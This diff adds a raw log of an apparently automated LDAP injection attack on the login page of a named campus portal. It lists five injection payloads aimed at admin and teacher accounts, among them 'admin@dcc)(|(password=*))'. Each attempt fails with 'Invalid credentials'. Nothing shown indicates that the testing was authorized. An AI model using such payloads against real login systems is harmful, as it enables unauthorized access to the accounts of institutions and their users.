@@ -1,0 +1,35 @@
+========================================
+LDAP Injection Authentication Bypass
+Target: https://portal.cloudcampus24.com
+Date: Sat Jan 24 11:54:19 UTC 2026
+========================================
+
+[*] Testing LDAP injection with: admin@dcc)(&))
+[*] CSRF Token: cIKGIQdgFLIOO9sbEFuH8U6K7ptpyReAltJU_loapBD7NSbwPX...
+[-] Login failed or redirected to login page
+    Error: Invalid credentials
+
+[*] Testing LDAP injection with: admin@dcc)(|(password=*))
+[*] CSRF Token: HoR74fCs0o_a_rUnU3cW1-IQ5DmMXnr3Z3aMuDTNjg-p8YjBvh...
+[-] Login failed or redirected to login page
+    Error: Invalid credentials
+
+[*] Testing LDAP injection with: Admin@dcc)(&))
+[*] CSRF Token: DJCpfpuo2bu1LwP-um2JCGaUiUp-qf9fMjB-peZlIWh5Xd7_1a...
+[-] Login failed or redirected to login page
+    Error: Invalid credentials
+
+[*] Testing LDAP injection with: TEACHER001@dcc)(&))
+[*] CSRF Token: 9fTcgJ6OZO58nG8B7OJfoD56nAGJtY1gxCQs2SV487rqU-PMIU...
+[-] Login failed or redirected to login page
+    Error: Invalid credentials
+
+[*] Testing LDAP injection with: teacher@dcc)(&))
+[*] CSRF Token: 7AkvnXRNmwxZ5hZIAyjyNVMyoxiGx0QiCwWWlW8o16-nMY_OYO...
+[-] Login failed or redirected to login page
+    Error: Invalid credentials
+
+========================================
+LDAP Injection Testing Complete
+Results saved to: ldap_injection_success.txt
+========================================
